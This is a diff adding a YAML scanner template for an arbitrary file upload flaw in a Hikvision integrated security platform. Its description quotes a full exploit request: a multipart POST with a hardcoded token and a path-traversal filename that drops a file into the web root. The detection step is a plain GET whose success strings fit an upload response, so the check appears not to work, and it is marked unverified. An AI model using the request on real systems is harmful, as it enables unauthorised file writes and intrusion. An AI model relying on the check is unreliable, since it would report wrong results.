@@ -1,0 +1,104 @@
+Id:
+VulnIde: 'vuln-Tss-20057'
+Name: '海康卫视综合安防 uploadAllPackage任意文件上传'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/portal/ui/login/..;/..;y4.js'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】海康卫视综合安防 uploadAllPackage任意文件上传
+  
+  【复现要点（语料节选）】
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /center_install/picUploadService/v1/uploadAllPackage/image HTTP/1.1
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/113.0
+  Accept: */*
+  Host: 192.168.52.228:8001
+  Accept-Encoding: gzip, deflate
+  Connection: close
+  Token: SElLIGlhL3NmaGNjaTY3WWxWK0Y6UzVCcjg1a2N1dENqVUNIOUM3SE1GamNkN2dnTE1BN1dGTDJldFE0UXFvbz0=
+  Content-Type: multipart/form-data; boundary=--------------------------553898708333958420021355
+  Content-Length: 233
+  ----------------------------553898708333958420021355
+  Content-Disposition: form-data; name="sendfile"; filename="../../../../components/tomcat85linux64.1/webapps/eportal/y4.js"
+  Content-Type: application/octet-stream
+  expzhizhuo
+  ----------------------------553898708333958420021355--
+  %3C/pre%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttp://ip/portal/ui/login/..;/..;y4.js
+  %3C/pre%3E
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-64403）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=164403
+  https://github.com/ibaiw/2024Hvv
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 海康卫视综合安防 uploadAllPackage任意文件上传
+    Description: |
+      【语料描述】海康卫视综合安防 uploadAllPackage任意文件上传
+      
+      【复现要点（语料节选）】
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /center_install/picUploadService/v1/uploadAllPackage/image HTTP/1.1
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/113.0
+      Accept: */*
+      Host: 192.168.52.228:8001
+      Accept-Encoding: gzip, deflate
+      Connection: close
+      Token: SElLIGlhL3NmaGNjaTY3WWxWK0Y6UzVCcjg1a2N1dENqVUNIOUM3SE1GamNkN2dnTE1BN1dGTDJldFE0UXFvbz0=
+      Content-Type: multipart/form-data; boundary=--------------------------553898708333958420021355
+      Content-Length: 233
+      ----------------------------553898708333958420021355
+      Content-Disposition: form-data; name="sendfile"; filename="../../../../components/tomcat85linux64.1/webapps/eportal/y4.js"
+      Content-Type: application/octet-stream
+      expzhizhuo
+      ----------------------------553898708333958420021355--
+      %3C/pre%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttp://ip/portal/ui/login/..;/..;y4.js
+      %3C/pre%3E
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-64403）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-64403)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-64403). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
